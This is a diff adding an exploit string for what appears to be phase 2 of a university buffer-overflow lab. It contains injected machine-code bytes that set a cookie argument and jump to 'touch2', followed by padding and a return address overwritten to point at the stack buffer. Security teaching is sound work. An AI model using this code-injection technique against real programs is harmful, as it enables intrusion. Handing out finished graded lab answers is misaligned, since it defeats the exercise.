@@ -1,0 +1,21 @@
+/* Phase 2: Call touch2 with cookie as argument */
+/* Cookie: 0x47db4e3a */
+/* Buffer: 0x55652788, size: 56 bytes */
+/* touch2: 0x555555555b96 */
+
+/* Injected code (19 bytes) */
+48 c7 c7 3a 4e db 47
+48 b8 96 5b 55 55 55
+55 00 00
+50
+c3
+
+/* Padding (56 - 19 = 37 bytes) */
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00
+
+/* Return address: buffer start (0x55652788) */
+88 27 65 55 00 00 00 00
